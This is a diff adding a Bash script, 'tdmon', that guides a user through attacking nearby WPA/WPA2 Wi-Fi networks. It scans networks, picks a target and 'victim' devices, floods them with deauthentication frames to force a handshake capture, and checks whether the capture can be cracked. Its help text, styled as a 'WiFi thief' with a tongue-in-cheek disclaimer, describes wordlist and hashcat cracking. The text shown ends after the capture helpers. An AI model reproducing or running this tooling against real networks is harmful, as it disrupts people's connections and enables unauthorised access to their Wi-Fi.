@@ -1,0 +1,1130 @@
+#!/usr/bin/env bash
+#
+# tdmon  —  friendly WPA/WPA2 handshake capture & audit helper
+#
+#   Scan nearby Wi-Fi (live) → Ctrl+C to stop → pick a target →
+#   choose "deauth only" or "capture & crack" → capture the handshake →
+#   crack with a wordlist (rockyou default, switchable) → hashcat fallback.
+#
+#   For auditing networks you own or are explicitly authorised to test.
+#   You alone are responsible for how you use it.
+#
+#   Usage:  sudo tdmon
+#
+set -u
+
+# ----------------------------------------------------------------------------
+# Look & feel
+# ----------------------------------------------------------------------------
+if [[ -t 1 ]]; then
+  BOLD=$'\e[1m'; DIM=$'\e[2m'; RESET=$'\e[0m'
+  RED=$'\e[31m'; GREEN=$'\e[32m'; YELLOW=$'\e[33m'
+  CYAN=$'\e[36m'; GREY=$'\e[90m'; WHITE=$'\e[97m'
+else
+  BOLD=''; DIM=''; RESET=''; RED=''; GREEN=''; YELLOW=''
+  CYAN=''; GREY=''; WHITE=''
+fi
+
+show_help() {
+cat <<EOF
+${BOLD}tdmon${RESET} — the friendly neighbourhood WiFi thief
+A guided WPA/WPA2 handshake capture & audit tool for Kali Linux.
+
+${BOLD}USAGE${RESET}
+  sudo tdmon [options]
+
+${BOLD}OPTIONS${RESET}
+  -h, --help        Show this help and exit.
+  --banner N        Force startup banner N (1-6) instead of a random one.
+                      1 Block Bandit   2 Wanted Poster   3 Kerala Kasavu
+                      4 Slim Hacker    5 Slant 3D        6 Loot Bag
+
+${BOLD}WHAT IT DOES (step by step)${RESET}
+  1. Puts your Wi-Fi adapter into monitor mode (your normal Wi-Fi drops
+     briefly; it is ALWAYS restored when tdmon exits, even on Ctrl+C).
+  2. Live-scans the air and shows a table of nearby networks:
+       SIG = signal, CH = channel, ENCRYPT = security,
+       CLNT = connected devices (you need 1+ to grab a handshake),
+       BSSID = the router's MAC, plus the network name.
+     Press ${BOLD}Ctrl+C${RESET} to stop scanning and choose.
+  3. You pick a target network by number.
+  4. You choose what to do:
+       1) Deauth only     - just kick devices off (no capture).
+       2) Capture & crack - deauth to force a handshake, then crack it.
+       3) PMKID           - clientless: ask the router for a PMKID directly
+                            (no deauth, no connected device needed). Great
+                            for networks with nobody currently connected.
+  5. ${BOLD}Deauth target${RESET} - you choose who gets kicked:
+       - Blanket: broadcast deauth to the whole network (all devices).
+       - Specific device: tdmon scans for connected clients, lists them,
+         and you pick one MAC to target (quieter, often enough to force
+         a single device to reconnect and hand over the handshake).
+  6. Capture mode keeps deauthing until a handshake is caught, then saves
+     the .cap file to /root/.
+  7. It tries to crack the password with a wordlist:
+       default = /usr/share/wordlists/rockyou.txt  (you can supply another).
+  8. If the wordlist fails, tdmon converts the capture to a hashcat
+     .hc22000 file (saved in /root/) and offers to either:
+       1) hand you that file to crack on a more powerful machine, or
+       2) run hashcat here now (mode 22000).
+
+${BOLD}FILES IT WRITES (in /root/)${RESET}
+  handshake_<net>_<time>.cap        raw captured handshake
+  tdmon_<net>_<time>.hc22000        hashcat-ready file (export it anywhere)
+  tdmon_hashcat_<net>.txt           hashcat result, if cracked locally
+
+${BOLD}REQUIREMENTS${RESET}
+  Root, a monitor-mode capable adapter, and the aircrack-ng suite.
+  Optional for the GPU route: hashcat and hcxtools (hcxpcapngtool).
+
+${BOLD}DISCLAIMER${RESET}
+  tdmon is for ACADEMIC and EDUCATIONAL purposes only — pure science, done
+  in your own lab, on your own router, like the responsible scholar you are.
+  Point it at the neighbour's WiFi and end up explaining your "research" to
+  someone with a badge and no sense of humour? That's a YOU problem.
+  If you get caught, you're on your own. The creator was just writing a
+  thesis, has never met you, and is NOT responsible for your life choices,
+  your criminal record, or your questionable taste in targets.
+
+${BOLD}LEGAL${RESET}
+  Only test networks you own or are explicitly authorised to audit.
+  Deauthing and cracking networks you do not own is illegal in most places.
+  You alone are responsible for how you use this tool.
+EOF
+}
+
+case "${1:-}" in
+  -h|--help) show_help; exit 0 ;;
+esac
+
+# --banner N  forces a specific startup banner (1..6); otherwise random.
+if [[ "${1:-}" == "--banner" && "${2:-}" =~ ^[1-6]$ ]]; then
+  export TDMON_BANNER="$2"; shift 2
+fi
+
+WORK="$(mktemp -d /tmp/tdmon.XXXXXX)"
+SCAN_PREFIX="$WORK/scan"
+CAP_PREFIX="$WORK/handshake"
+WORDLIST="/usr/share/wordlists/rockyou.txt"
+
+MON=""           # monitor interface name, once started
+BASE_IFACE=""    # the managed interface we started from
+SCAN_PID=""
+CAP_PID=""
+KILLED_SERVICES=0
+SCAN_STOP=0
+DEAUTH_STOP=0
+TARGET_CLIENT=""   # empty = blanket/broadcast deauth; otherwise a client MAC
+T_BSSID=""; T_CH=""; T_ESSID=""; T_CL=""
+
+# ----------------------------------------------------------------------------
+# Helpers
+# ----------------------------------------------------------------------------
+say()   { printf '%s\n' "$*"; }
+info()  { printf '%s[*]%s %s\n' "$CYAN" "$RESET" "$*"; }
+ok()    { printf '%s[+]%s %s\n' "$GREEN" "$RESET" "$*"; }
+warn()  { printf '%s[!]%s %s\n' "$YELLOW" "$RESET" "$*"; }
+err()   { printf '%s[x]%s %s\n' "$RED" "$RESET" "$*" >&2; }
+rule()  { printf '%s' "$GREY"; printf '%.0s─' $(seq 1 "${1:-74}"); printf '%s\n' "$RESET"; }
+
+# Which banner to show. Set by --banner N / TDMON_BANNER, else random 1..6.
+BANNER_CHOICE="${TDMON_BANNER:-0}"
+
+# Auto-sized, centered box with double border (╔═╗).
+box_center() {
+  local max=0 l; for l in "$@"; do (( ${#l} > max )) && max=${#l}; done
+  local bar; printf -v bar '%*s' $((max+2)) ''; bar=${bar// /═}
+  printf '   ╔%s╗\n' "$bar"
+  for l in "$@"; do
+    local total=$((max-${#l})) left right; left=$((total/2)); right=$((total-left))
+    printf '   ║ %*s%s%*s ║\n' "$left" '' "$l" "$right" ''
+  done
+  printf '   ╚%s╝\n' "$bar"
+}
+# Auto-sized, left-aligned box with single border (┌─┐).
+box_left() {
+  local max=0 l; for l in "$@"; do (( ${#l} > max )) && max=${#l}; done
+  local bar; printf -v bar '%*s' $((max+2)) ''; bar=${bar// /─}
+  printf '   ┌%s┐\n' "$bar"
+  for l in "$@"; do printf '   │ %-*s │\n' "$max" "$l"; done
+  printf '   └%s┘\n' "$bar"
+}
+
+draw_banner() {
+  local n="$1"
+  printf '%s' "$CYAN$BOLD"
+  case "$n" in
+    1)
+      cat <<'EOF'
+   ████████ ██████  ███    ███  ██████  ███    ██
+      ██    ██   ██ ████  ████ ██    ██ ████   ██
+      ██    ██   ██ ██ ████ ██ ██    ██ ██ ██  ██
+      ██    ██   ██ ██  ██  ██ ██    ██ ██  ██ ██
+      ██    ██████  ██      ██  ██████  ██   ████
+EOF
+      printf '%s   the friendly neighbourhood WiFi thief%s\n' "$BOLD$WHITE" "$RESET"
+      printf '%s   "your handshake is my handshake now, chetta."%s\n' "$DIM" "$RESET"
+      ;;
+    2)
+      box_center \
+        "W A N T E D" \
+        "T  D  M  O  N" \
+        "for crimes against weak WiFi" \
+        "REWARD: one (1) free handshake" \
+        "last seen: wearing a mundu"
+      ;;
+    3)
+      cat <<'EOF'
+   ≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋
+          T · D · M · O · N
+     നമസ്കാരം — your WiFi is my WiFi now
+   ≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋≋
+EOF
+      ;;
+    4)
+      box_left \
+        "[ tdmon ]" \
+        ">> intercepting handshakes since 2026" \
+        ">> loyalty: none -- mask: on"
+      ;;
+    5)
+      cat <<'EOF'
+      _____________  __  _______  _   __
+     /_  __/ __ \   |/  |/  / __ \/ | / /
+      / / / / / /|  / /|_/ / / / /  |/ /
+     / / / /_/ /|  / /  / / /_/ / /|  /
+    /_/ /_____/ |_/_/  /_/\____/_/ |_/
+         ~ silent. masked. online. ~
+EOF
+      ;;
+    6)
+      cat <<'EOF'
+               ,---.
+              / o o \        T D M O N
+              \  ₹  /     swag bag contents:
+               `-+-'         1x handshake
+              /     \        0x remorse
+             / ₹₹₹₹₹ \
+            (_________)
+EOF
+      ;;
+  esac
+  printf '%s' "$RESET"
+}
+
+logo() {
+  # ANSI: clear screen + scrollback, cursor home (more reliable than `clear`).
+  printf '\033[3J\033[2J\033[H'
+  # Pick once per run, then keep it stable across redraws.
+  if [[ "$BANNER_CHOICE" == 0 ]]; then
+    BANNER_CHOICE=$(( (RANDOM % 6) + 1 ))
+  fi
+  draw_banner "$BANNER_CHOICE"
+  echo
+}
+
+# dBm -> fixed-width signal bar
+bars() {
+  local p="$1"
+  [[ "$p" =~ ^-?[0-9]+$ ]] || { printf '    '; return; }
+  local n=0
+  if   (( p >= -55 )); then n=4
+  elif (( p >= -67 )); then n=3
+  elif (( p >= -78 )); then n=2
+  elif (( p >= -90 )); then n=1
+  else n=0; fi
+  local full col
+  case $n in
+    4) full="▂▄▆█"; col="$GREEN";;
+    3) full="▂▄▆·"; col="$GREEN";;
+    2) full="▂▄··"; col="$YELLOW";;
+    1) full="▂···"; col="$RED";;
+    *) full="····"; col="$RED";;
+  esac
+  printf '%s%s%s' "$col" "$full" "$RESET"
+}
+
+# Ask blanket vs specific; if specific, scan the target for clients and pick.
+pick_deauth_target() {
+  TARGET_CLIENT=""
+  echo
+  say "  Who gets the boot?"
+  printf '    %s1%s) Blanket        %s(kick EVERY device on the network)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+  printf '    %s2%s) One device     %s(pick a single connected victim)%s\n\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+  local w
+  while true; do
+    printf '  %sChoose 1 or 2:%s ' "$BOLD" "$RESET"; read -r w
+    [[ "$w" == 1 || "$w" == 2 ]] && break
+    warn "1 or 2. Pick your level of rudeness."
+  done
+  if [[ "$w" == 1 ]]; then
+    info "Blanket mode: everyone on '$T_ESSID' is getting kicked."
+    return
+  fi
+
+  # Specific device: read the client list from the already-running capture.
+  info "Reading connected devices from the live capture..."
+  sleep 3
+  local csv; csv="$(ls -t "${CAP_PREFIX}"-*.csv 2>/dev/null | head -n1)"
+  local -a CMAC CPWR CPKT
+  if [[ -n "$csv" ]]; then
+    while IFS=$'\t' read -r mac pwr pkt; do
+      [[ -z "$mac" ]] && continue
+      CMAC+=("$mac"); CPWR+=("$pwr"); CPKT+=("$pkt")
+    done < <(awk -F',' -v tgt="$T_BSSID" '
+      function trim(s){ gsub(/^[ \t\r]+|[ \t\r]+$/,"",s); return s }
+      BEGIN{ sec=0 }
+      /^Station MAC,/{ sec=1; next }
+      /^BSSID,/{ sec=0 }
+      sec==1 && NF>=6 {
+        mac=trim($1); assoc=trim($6)
+        if (mac ~ /:/ && toupper(assoc)==toupper(tgt))
+          printf "%s\t%s\t%s\n", mac, trim($4), trim($5)
+      }' "$csv")
+  fi
+
+  if (( ${#CMAC[@]} == 0 )); then
+    warn "Couldn't spot any connected devices right now."
+    warn "Falling back to blanket deauth (the whole network)."
+    TARGET_CLIENT=""
+    return
+  fi
+
+  echo
+  say "  ${BOLD}Connected devices on '$T_ESSID':${RESET}"
+  printf '    %s0%s) Blanket (all devices)\n' "$BOLD" "$RESET"
+  local j
+  for j in "${!CMAC[@]}"; do
+    printf '    %s%d%s) %-18s  signal %-4s  pkts %s\n' \
+      "$BOLD" "$((j+1))" "$RESET" "${CMAC[$j]}" "${CPWR[$j]}" "${CPKT[$j]}"
+  done
+  echo
+  local sel
+  while true; do
+    printf '  %sPick a victim%s (0-%d): ' "$BOLD" "$RESET" "${#CMAC[@]}"
+    read -r sel
+    [[ "$sel" =~ ^[0-9]+$ ]] && (( sel>=0 && sel<=${#CMAC[@]} )) && break
+    warn "Enter a number between 0 and ${#CMAC[@]}."
+  done
+  if (( sel == 0 )); then
+    TARGET_CLIENT=""
+    info "Blanket mode: the whole network it is."
+  else
+    TARGET_CLIENT="${CMAC[$((sel-1))]}"
+    info "Locked on device: $TARGET_CLIENT"
+  fi
+}
+
+cleanup() {
+  trap '' INT TERM
+  echo
+  info "Cleaning up..."
+  [[ -n "$CAP_PID"  ]] && kill "$CAP_PID"  2>/dev/null
+  [[ -n "$SCAN_PID" ]] && kill "$SCAN_PID" 2>/dev/null
+  wait 2>/dev/null
+  if [[ -n "$MON" ]]; then
+    airmon-ng stop "$MON" >/dev/null 2>&1
+  fi
+  if (( KILLED_SERVICES )); then
+    info "Restarting network services..."
+    systemctl restart NetworkManager >/dev/null 2>&1 \
+      || service network-manager restart >/dev/null 2>&1 || true
+  fi
+  ok "The mundu is folded, the mask is off. Your Wi-Fi returns in a few seconds, innocent as ever."
+  [[ -n "${KEEP_WORK:-}" ]] || rm -rf "$WORK"
+}
+trap cleanup EXIT
+trap 'exit 130' INT TERM
+
+# ----------------------------------------------------------------------------
+# Pre-flight
+# ----------------------------------------------------------------------------
+logo
+if [[ $EUID -ne 0 ]]; then
+  err "A thief needs keys to the house. Re-run with root:  sudo $0"
+  exit 1
+fi
+printf '%s  For "academic purposes" only. Rob only your own house.%s\n' "$YELLOW$BOLD" "$RESET"
+printf '%s  Get caught on someone else'"'"'s and you'"'"'re on your own — I just wrote a thesis.%s\n\n' "$YELLOW$BOLD" "$RESET"
+
+# ----------------------------------------------------------------------------
+# Pick the wireless interface
+# ----------------------------------------------------------------------------
+mapfile -t IFACES < <(iw dev 2>/dev/null | awk '/Interface/{print $2}')
+if (( ${#IFACES[@]} == 0 )); then
+  err "No wireless interface found. A thief with no hands. Plug the adapter in."; exit 1
+elif (( ${#IFACES[@]} == 1 )); then
+  BASE_IFACE="${IFACES[0]}"
+  info "Using wireless interface: ${BOLD}$BASE_IFACE${RESET}"
+else
+  say "Which wireless interface do you want to use?"
+  select pick in "${IFACES[@]}"; do [[ -n "$pick" ]] && { BASE_IFACE="$pick"; break; }; done
+fi
+
+# ----------------------------------------------------------------------------
+# Pre-flight self-check  (adapter / tools / monitor / INJECTION)
+# ----------------------------------------------------------------------------
+CHK_FAIL=0
+step() { printf '  %s[~]%s %-46s' "$CYAN" "$RESET" "$1"; sleep 0.3; }
+pass() { printf '%s[ OK ]%s %s\n'   "$GREEN"  "$RESET" "${1:-}"; }
+fail() { printf '%s[FAIL]%s %s\n'   "$RED"    "$RESET" "${1:-}"; CHK_FAIL=1; }
+note() { printf '%s[WARN]%s %s\n'   "$YELLOW" "$RESET" "${1:-}"; }
+
+suite_missing() {  # which aircrack tools are absent
+  local m="" t
+  for t in airmon-ng airodump-ng aireplay-ng aircrack-ng; do
+    command -v "$t" >/dev/null 2>&1 || m+="$t "
+  done
+  printf '%s' "$m"
+}
+
+# Offer to apt-install a package.  $1 = package, $2 = friendly name.
+offer_install() {
+  printf '      %sInstall %s now?%s  (sudo apt install %s)  [Y/n]: ' \
+    "$BOLD" "$2" "$RESET" "$1"
+  local a; read -r a
+  [[ "$a" =~ ^[Nn] ]] && { warn "Skipped $1 — you can install it later with: sudo apt install $1"; return 1; }
+  info "Running apt-get install $1 ... (needs internet)"
+  apt-get update -y >/dev/null 2>&1
+  if DEBIAN_FRONTEND=noninteractive apt-get install -y "$1" >/dev/null 2>&1; then
+    ok "$1 installed."; return 0
+  else
+    err "apt couldn't install $1. Try manually:  sudo apt install $1"; return 1
+  fi
+}
+
+logo
+printf '%s  Casing the joint before the heist%s — checking your gear:%s\n\n' "$BOLD" "$RESET" "$RESET"
+
+# 1) Root
+step "Root privileges"
+(( EUID == 0 )) && pass "running as root" || fail "need root"
+
+# 2) aircrack-ng suite  (critical; offer to install if missing)
+step "aircrack-ng toolkit"
+MISS="$(suite_missing)"
+if [[ -n "$MISS" ]]; then
+  printf '%s[FAIL]%s missing: %s\n' "$RED" "$RESET" "$MISS"
+  offer_install "aircrack-ng" "the aircrack-ng suite"
+  MISS="$(suite_missing)"
+fi
+if [[ -z "$MISS" ]]; then pass "all tools present"; else fail "still missing: $MISS"; fi
+
+# 2b) iw  (critical; its own package)
+step "iw (wireless config tool)"
+if command -v iw >/dev/null 2>&1; then
+  pass "present"
+else
+  printf '%s[FAIL]%s not found\n' "$RED" "$RESET"
+  offer_install "iw" "iw"
+  command -v iw >/dev/null 2>&1 && pass "present" || fail "still missing: iw"
+fi
+
+# 3) Adapter + chipset
+step "Wireless adapter"
+CHIP="$(airmon-ng 2>/dev/null | awk -v i="$BASE_IFACE" '$2==i{$1="";$2="";sub(/^[ \t]+/,"");print}' | head -n1)"
+[[ -z "$CHIP" ]] && CHIP="driver $(cat /sys/class/net/$BASE_IFACE/device/uevent 2>/dev/null | grep -i driver | head -n1)"
+pass "$BASE_IFACE  [${CHIP:-unknown chipset}]"
+
+# 4) Monitor mode (actually enable it)
+step "Monitor mode"
+if airmon-ng check kill >/dev/null 2>&1; then KILLED_SERVICES=1; fi
+airmon-ng start "$BASE_IFACE" >/dev/null 2>&1
+MON="$(iw dev 2>/dev/null | awk '/Interface/{i=$2} /type monitor/{print i}' | head -n1)"
+if [[ -z "$MON" ]]; then
+  for cand in "${BASE_IFACE}mon" "$BASE_IFACE" mon0; do
+    iw dev "$cand" info >/dev/null 2>&1 && { MON="$cand"; break; }
+  done
+fi
+if [[ -n "$MON" ]]; then pass "enabled on $MON"; else fail "card refused monitor mode"; fi
+
+# 5) Packet injection  (proves deauth will work)
+step "Packet injection (deauth capability)"
+if [[ -n "$MON" ]]; then
+  INJ="$(timeout 20 aireplay-ng --test "$MON" 2>&1)"
+  if grep -qi "Injection is working" <<<"$INJ"; then
+    pass "injection confirmed"
+  else
+    note "no confirmation (no APs replied?) — deauth MAY still work"
+  fi
+else
+  fail "skipped (no monitor interface)"
+fi
+
+# 6) Capture sanity (airodump can open the interface)
+# airodump-ng ignores plain SIGTERM, so stop it with SIGINT and a hard kill-after.
+step "Capture engine"
+if [[ -n "$MON" ]]; then
+  timeout -s INT -k 3 6 airodump-ng "$MON" --write-interval 1 \
+     --output-format csv -w "$WORK/selftest" >/dev/null 2>&1
+  if ls "$WORK/selftest"-*.csv >/dev/null 2>&1; then pass "airodump can capture"
+  else note "could not verify capture (will still try later)"; fi
+else
+  fail "skipped (no monitor interface)"
+fi
+rm -f "$WORK/selftest"-*.csv 2>/dev/null
+
+# 7) Optional cracking extras (offer to install, never fatal)
+step "hashcat (optional, GPU route)"
+if command -v hashcat >/dev/null 2>&1; then
+  pass "found"
+else
+  note "not installed (export route still works without it)"
+  offer_install "hashcat" "hashcat"
+fi
+step "hcxtools (optional, hashcat export)"
+if command -v hcxpcapngtool >/dev/null 2>&1; then
+  pass "found"
+else
+  note "not installed (needed only for the hashcat export)"
+  offer_install "hcxtools" "hcxtools"
+fi
+
+echo
+if (( CHK_FAIL )); then
+  err "Heist aborted: a critical check failed above. Fix it and try again."
+  exit 1
+fi
+ok "All systems go. Deauth + capture are armed and ready."
+printf '  %sPress ENTER to start casing the neighbourhood...%s ' "$DIM" "$RESET"
+read -r _
+# ----------------------------------------------------------------------------
+# Scan / target arrays + parsing
+# ----------------------------------------------------------------------------
+declare -a B_BSSID B_CH B_PWR B_ENC B_ESSID B_CLIENTS
+
+parse_csv() {   # emit one TAB-separated row per AP (no array writes here)
+  local csv; csv="$(ls -t "${SCAN_PREFIX}"-*.csv 2>/dev/null | head -n1)"
+  [[ -z "$csv" ]] && return
+  awk -F',' '
+    function trim(s){ gsub(/^[ \t\r]+|[ \t\r]+$/,"",s); return s }
+    BEGIN{ section=0 }
+    /^BSSID,/{ section=1; next }
+    /^Station MAC,/{ section=2; next }
+    NF<=1 { next }
+    section==1 {
+      bssid=trim($1); if (bssid=="" || bssid !~ /:/) next
+      ap_ch[bssid]=trim($4); ap_enc[bssid]=trim($6); ap_pwr[bssid]=trim($9); ap_essid[bssid]=trim($14)
+      order[++n]=bssid
+    }
+    section==2 { assoc=trim($6); if (assoc ~ /:/) clients[assoc]++ }
+    END{ for (i=1;i<=n;i++){ b=order[i]
+      printf "%s\t%s\t%s\t%s\t%s\t%d\n", b, ap_ch[b], ap_pwr[b], ap_enc[b], ap_essid[b], clients[b]+0 } }
+  ' "$csv"
+}
+
+load_sorted() {   # RESET then fill the arrays (reset must be in THIS shell)
+  B_BSSID=(); B_CH=(); B_PWR=(); B_ENC=(); B_ESSID=(); B_CLIENTS=()
+  local b ch pwr enc essid cl
+  while IFS=$'\t' read -r b ch pwr enc essid cl; do
+    [[ -z "$b" ]] && continue
+    B_BSSID+=("$b"); B_CH+=("$ch"); B_PWR+=("$pwr")
+    B_ENC+=("$enc"); B_ESSID+=("$essid"); B_CLIENTS+=("$cl")
+  done < <(parse_csv | sort -t$'\t' -k3 -nr)
+}
+
+render_table() {   # $1 = status label, $2 = phase (scan|pick)
+  logo
+  printf '%s  Live scan%s   —   %s%d%s networks   ·   %s\n\n' \
+    "$BOLD" "$RESET" "$GREEN" "${#B_BSSID[@]}" "$RESET" "$1"
+  printf '  %s%-3s %-5s %-5s %-9s %-5s %-18s %s%s\n' \
+    "$BOLD" "#" "SIG" "CH" "ENCRYPT" "CLNT" "BSSID" "NETWORK NAME" "$RESET"
+  rule 74
+  local i
+  for i in "${!B_BSSID[@]}"; do
+    local name="${B_ESSID[$i]}"; [[ -z "$name" ]] && name="${GREY}<hidden>${RESET}"
+    local enc="${B_ENC[$i]}"; enc="${enc// /}"
+    local cl="${B_CLIENTS[$i]}"; local clcol="$GREY"; (( cl > 0 )) && clcol="$GREEN$BOLD"
+    printf '  %s%-3s%s ' "$BOLD" "$((i+1))" "$RESET"
+    printf '%s  ' "$(bars "${B_PWR[$i]}")"
+    printf '%-5s ' "${B_CH[$i]}"
+    printf '%-9s ' "${enc:0:9}"
+    printf '%s%-5s%s ' "$clcol" "$cl" "$RESET"
+    printf '%s%-18s%s ' "$DIM" "${B_BSSID[$i]}" "$RESET"
+    printf '%s\n' "$name"
+  done
+  rule 74
+  printf '  %sCLNT%s = devices connected (need 1+ to catch a handshake)\n' "$GREEN$BOLD" "$RESET"
+  if [[ "$2" == scan ]]; then
+    printf '\n  %sScanning...  press %sCtrl+C%s%s to stop and choose a target%s\n' \
+      "$YELLOW" "$BOLD" "$RESET" "$YELLOW" "$RESET"
+  fi
+}
+
+# ----------------------------------------------------------------------------
+# Scan phase  (Ctrl+C stops scanning)
+# ----------------------------------------------------------------------------
+scan_phase() {
+  SCAN_STOP=0
+  rm -f "${SCAN_PREFIX}"-*.csv 2>/dev/null
+  airodump-ng --band abg --write-interval 1 --output-format csv \
+              -w "$SCAN_PREFIX" "$MON" >/dev/null 2>&1 &
+  SCAN_PID=$!
+  local START; START=$(date +%s)
+  trap 'SCAN_STOP=1' INT
+  sleep 2
+  while (( SCAN_STOP == 0 )); do
+    load_sorted
+    render_table "$(( $(date +%s) - START ))s elapsed" scan
+    sleep 3
+  done
+  trap 'exit 130' INT
+  kill "$SCAN_PID" 2>/dev/null; wait "$SCAN_PID" 2>/dev/null; SCAN_PID=""
+  load_sorted
+}
+
+# ----------------------------------------------------------------------------
+# Target selection.  Returns: 0 picked (T_* set) | 1 rescan | 2 quit
+# ----------------------------------------------------------------------------
+select_target() {
+  if (( ${#B_BSSID[@]} == 0 )); then
+    render_table "nothing found" pick
+    warn "Empty street — no networks seen."
+    printf '  %sr%s = scan again,  %sq%s = quit: ' "$BOLD" "$RESET" "$BOLD" "$RESET"
+    local a; read -r a
+    [[ "$a" =~ ^[Qq] ]] && return 2 || return 1
+  fi
+  render_table "scan complete" pick
+  echo
+  local c
+  while true; do
+    printf '  %sPoint at your mark%s (1-%d),  %sr%s=rescan,  %sq%s=quit: ' \
+      "$BOLD" "$RESET" "${#B_BSSID[@]}" "$BOLD" "$RESET" "$BOLD" "$RESET"
+    read -r c
+    case "$c" in
+      q|Q) return 2 ;;
+      r|R) return 1 ;;
+    esac
+    [[ "$c" =~ ^[0-9]+$ ]] && (( c>=1 && c<=${#B_BSSID[@]} )) && break
+    warn "Pick a number 1-${#B_BSSID[@]}, or r / q."
+  done
+  local idx=$((c-1))
+  T_BSSID="${B_BSSID[$idx]}"; T_CH="${B_CH[$idx]}"
+  T_ESSID="${B_ESSID[$idx]}"; T_CL="${B_CLIENTS[$idx]}"
+  [[ -z "$T_ESSID" ]] && T_ESSID="<hidden>"
+  return 0
+}
+
+# ----------------------------------------------------------------------------
+# Deauth + capture helpers
+# ----------------------------------------------------------------------------
+# Pull the "sent|acknowledged" ACK figure out of aireplay-ng output.
+last_acks() { grep -oE '\[ *[0-9]+\|[0-9]+ ACKs\]' <<<"$1" | tail -n1; }
+
+# Connected client MACs for the target, from the live capture CSV (one/line).
+target_clients() {
+  local csv; csv="$(ls -t "${CAP_PREFIX}"-*.csv 2>/dev/null | head -n1)"
+  [[ -z "$csv" ]] && return
+  awk -F',' -v tgt="$T_BSSID" '
+    function trim(s){ gsub(/^[ \t\r]+|[ \t\r]+$/,"",s); return s }
+    /^Station MAC,/{ sec=1; next } /^BSSID,/{ sec=0 }
+    sec==1 && NF>=6 { m=trim($1); a=trim($6); if (m ~ /:/ && toupper(a)==toupper(tgt)) print m }
+  ' "$csv"
+}
+
+# One deauth round. Targeted at the chosen client, or cycled across EVERY
+# connected client (far more effective than broadcast) + a small broadcast
+# sweep for stragglers. Returns the combined aireplay-ng output.
+deauth_round() {
+  local out="" c
+  if [[ -n "$TARGET_CLIENT" ]]; then
+    out="$(aireplay-ng --deauth 6 -a "$T_BSSID" -c "$TARGET_CLIENT" "$MON" 2>&1)"
+  else
+    local -a cl; mapfile -t cl < <(target_clients)
+    for c in "${cl[@]}"; do
+      [[ -z "$c" ]] && continue
+      out+="$(aireplay-ng --deauth 3 -a "$T_BSSID" -c "$c" "$MON" 2>&1)"$'\n'
+    done
+    out+="$(aireplay-ng --deauth 3 -a "$T_BSSID" "$MON" 2>&1)"
+  fi
+  printf '%s' "$out"
+}
+
+# Target data-frame count + client count from the capture CSV.
+cap_stats() {
+  local csv; csv="$(ls -t "${CAP_PREFIX}"-*.csv 2>/dev/null | head -n1)"
+  [[ -z "$csv" ]] && { printf '0\t0'; return; }
+  awk -F',' -v tgt="$T_BSSID" '
+    function trim(s){ gsub(/^[ \t\r]+|[ \t\r]+$/,"",s); return s }
+    BEGIN{ sec=0; data=0; cl=0 }
+    /^BSSID,/{ sec=1; next }
+    /^Station MAC,/{ sec=2; next }
+    sec==1 && toupper(trim($1))==toupper(tgt){ data=trim($11) }
+    sec==2 && toupper(trim($6))==toupper(tgt){ cl++ }
+    END{ printf "%s\t%d", (data==""?0:data), cl }
+  ' "$csv"
+}
+
+# EAPOL (handshake) frames captured so far — the learning metric.
+eapol_count() {
+  [[ -f "$CAPFILE" ]] || { echo 0; return; }
+  tshark -r "$CAPFILE" -Y eapol 2>/dev/null | grep -c .
+}
+
+# Authoritative gate: if hcxpcapngtool extracts a hash (EAPOL or PMKID),
+# the material is real and crackable.
+hs_crackable() {
+  [[ -f "$CAPFILE" ]] || return 1
+  command -v hcxpcapngtool >/dev/null 2>&1 || return 1
+  hcxpcapngtool -o "$WORK/live.hc22000" "$CAPFILE" >/dev/null 2>&1
+  [[ -s "$WORK/live.hc22000" ]]
+}
+
+# Secondary handshake check (aircrack-ng) when hcxtools is unavailable.
+handshake_found() {
+  hs_crackable && return 0
+  [[ -f "$CAPFILE" ]] || return 1
+  aircrack-ng "$CAPFILE" 2>/dev/null | grep -iE "$T_BSSID" | grep -qiE "1 handshake"
+}
+
+# 802.11w / PMF status from the beacon: required | optional | none | unknown
+pmf_status() {
+  local cap; cap="$(ls -t "${CAP_PREFIX}"-*.cap 2>/dev/null | head -n1)"
+  [[ -z "$cap" || ! -f "$cap" ]] && { echo unknown; return; }
+  local line mfpr mfpc
+  line="$(tshark -r "$cap" -Y "wlan.fc.type_subtype==0x08 && wlan.bssid==$T_BSSID" \
+          -T fields -e wlan.rsn.capabilities.mfpr -e wlan.rsn.capabilities.mfpc \
+          2>/dev/null | grep -E '[01]' | tail -n1)"
+  [[ -z "$line" ]] && { echo unknown; return; }
+  mfpr="$(awk -F'\t' '{print $1}' <<<"$line")"
+  mfpc="$(awk -F'\t' '{print $2}' <<<"$line")"
+  if [[ "$mfpr" == 1 ]]; then echo required
+  elif [[ "$mfpc" == 1 ]]; then echo optional
+  else echo none; fi
+}
+
+# Report PMF to the user. Returns 0 = deauth viable, 1 = blocked (PMF required).
+report_pmf() {
+  case "$1" in
+    required)
+      warn "802.11w (PMF) is ${BOLD}REQUIRED${RESET} on this network."
+      say  "  ${GREY}Management frames are cryptographically protected, so deauth is${RESET}"
+      say  "  ${GREY}ignored by design. No tool can force it here — that's the point of PMF.${RESET}"
+      say  "  ${GREY}Options: wait for a device to reconnect on its own, or use a PMKID${RESET}"
+      say  "  ${GREY}attack (roadmap Phase 2), which needs no deauth at all.${RESET}"
+      return 1 ;;
+    optional)
+      warn "802.11w (PMF) is ${BOLD}optional${RESET} here — deauth may work on older clients only." ;;
+    none)
+      ok "No PMF detected — classic deauth should work fine." ;;
+    *)
+      info "PMF status unknown (no beacon read yet) — proceeding." ;;
+  esac
+  return 0
+}
+
+# Start the background capture (pcap+csv) locked to the target channel.
+start_capture() {
+  info "Locking the card to channel $T_CH and starting the capture"
+  printf '%s      airodump-ng -c %s --bssid %s -w <cap> (pcap+csv)%s\n' "$DIM" "$T_CH" "$T_BSSID" "$RESET"
+  rm -f "${CAP_PREFIX}"-*.cap "${CAP_PREFIX}"-*.csv 2>/dev/null
+  airodump-ng -c "$T_CH" --bssid "$T_BSSID" -w "$CAP_PREFIX" \
+              --output-format pcap,csv "$MON" >/dev/null 2>&1 &
+  CAP_PID=$!
+  CAPFILE="${CAP_PREFIX}-01.cap"
+}
+stop_capture() { kill "$CAP_PID" 2>/dev/null; wait "$CAP_PID" 2>/dev/null; CAP_PID=""; }
+
